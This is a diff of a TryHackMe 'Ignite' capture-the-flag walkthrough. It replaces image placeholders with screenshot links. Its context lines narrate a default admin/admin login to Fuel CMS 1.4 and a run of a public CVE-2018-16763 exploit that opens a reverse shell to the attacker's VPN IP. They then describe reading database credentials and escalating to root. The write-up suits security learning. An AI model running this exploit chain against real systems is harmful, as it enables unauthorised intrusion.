@@ -54,7 +54,7 @@ The website displayed the default Fuel CMS welcome page.
 
 The page revealed that the installed Fuel CMS version was 1.4.
 
-![Fuel CMS Website](PASTE_IMAGE_URL_02_HERE)
+![Fuel CMS Website](https://raw.githubusercontent.com/Kabilash-93/TryHackMe-Writeups/refs/heads/main/Walkthroughs/Images/Ignite/02-fuel-cms-website.png.png)
 
 ### 3. Admin Panel Enumeration
 
@@ -67,7 +67,7 @@ Username: admin
 Password: admin
 ```
 
-![Default Admin Credentials](PASTE_IMAGE_URL_03_HERE)
+![Default Admin Credentials](https://raw.githubusercontent.com/Kabilash-93/TryHackMe-Writeups/refs/heads/main/Walkthroughs/Images/Ignite/03-default-admin-credentials.png.png)
 
 I navigated to the Fuel CMS admin login page.
 
@@ -77,11 +77,11 @@ http://<TARGET_IP>/fuel
 
 I entered the discovered credentials and successfully logged in.
 
-![Admin Login](PASTE_IMAGE_URL_04_HERE)
+![Admin Login](https://raw.githubusercontent.com/Kabilash-93/TryHackMe-Writeups/refs/heads/main/Walkthroughs/Images/Ignite/04-admin-login.png.png)
 
 After successful authentication, I gained access to the Fuel CMS administration dashboard.
 
-![Admin Dashboard](PASTE_IMAGE_URL_05_HERE)
+![Admin Dashboard](https://raw.githubusercontent.com/Kabilash-93/TryHackMe-Writeups/refs/heads/main/Walkthroughs/Images/Ignite/05-admin-dashboard.png.png)
 
 ### 4. Vulnerability Identification
 
@@ -97,7 +97,7 @@ CVE: CVE-2018-16763
 
 The vulnerability allows remote code execution in affected Fuel CMS versions.
 
-![Exploit Database](PASTE_IMAGE_URL_06_HERE)
+![Exploit Database](https://raw.githubusercontent.com/Kabilash-93/TryHackMe-Writeups/refs/heads/main/Walkthroughs/Images/Ignite/06-exploit-database.png.png)
 
 ### 5. Exploit Research
 
@@ -109,7 +109,7 @@ https://github.com/ice-wzl/Fuel-1.4.1-RCE-Updated
 
 This repository contains an updated Python exploit for the Fuel CMS remote code execution vulnerability.
 
-![GitHub Exploit Repository](PASTE_IMAGE_URL_07_HERE)
+![GitHub Exploit Repository](https://raw.githubusercontent.com/Kabilash-93/TryHackMe-Writeups/refs/heads/main/Walkthroughs/Images/Ignite/07-github-exploit-repository.png.png)
 
 ### 6. Initial Access
 
@@ -133,7 +133,7 @@ python3 Fuel-1.4.1-RCE-Updated/Fuel-Updated.py http://<TARGET_IP>/ <VPN_IP> 1234
 
 The exploit successfully connected back to my Netcat listener, giving me a reverse shell on the target machine.
 
-![Exploit Execution and Reverse Shell](PASTE_IMAGE_URL_08_HERE)
+![Exploit Execution and Reverse Shell](https://raw.githubusercontent.com/Kabilash-93/TryHackMe-Writeups/refs/heads/main/Walkthroughs/Images/Ignite/08-exploit-reverse-shell.png.png)
 
 ### 7. User Flag
 
@@ -160,7 +160,7 @@ I found the `flag.txt` file and retrieved the user flag.
 cat flag.txt
 ```
 
-![User Flag](PASTE_IMAGE_URL_09_HERE)
+![User Flag](https://raw.githubusercontent.com/Kabilash-93/TryHackMe-Writeups/refs/heads/main/Walkthroughs/Images/Ignite/09-user-flag.png.png)
 
 ### 8. Privilege Escalation
 
@@ -182,7 +182,7 @@ ls
 
 I found the `database.php` configuration file.
 
-![Application Configuration Directory](PASTE_IMAGE_URL_10_HERE)
+![Application Configuration Directory](https://raw.githubusercontent.com/Kabilash-93/TryHackMe-Writeups/refs/heads/main/Walkthroughs/Images/Ignite/10-configuration-directory.png.png)
 
 ### 9. Database Credential Discovery
 
@@ -201,11 +201,11 @@ Username: root
 Password: mememe
 ```
 
-![Database Configuration File](PASTE_IMAGE_URL_11_HERE)
+![Database Configuration File](https://raw.githubusercontent.com/Kabilash-93/TryHackMe-Writeups/refs/heads/main/Walkthroughs/Images/Ignite/11-database-configuration.png.png)
 
 The database configuration showed the credentials used by the application to connect to its database.
 
-![Discovered Database Credentials](PASTE_IMAGE_URL_12_HERE)
+![Discovered Database Credentials](https://raw.githubusercontent.com/Kabilash-93/TryHackMe-Writeups/refs/heads/main/Walkthroughs/Images/Ignite/12-database-credentials.png.png)
 
 ### 10. Root Access
 
@@ -248,7 +248,7 @@ I found the `root.txt` file and retrieved the root flag.
 cat root.txt
 ```
 
-![Root Flag](PASTE_IMAGE_URL_13_HERE)
+![Root Flag](https://raw.githubusercontent.com/Kabilash-93/TryHackMe-Writeups/refs/heads/main/Walkthroughs/Images/Ignite/13-root-flag.png.png)
 
 ### Conclusion
 
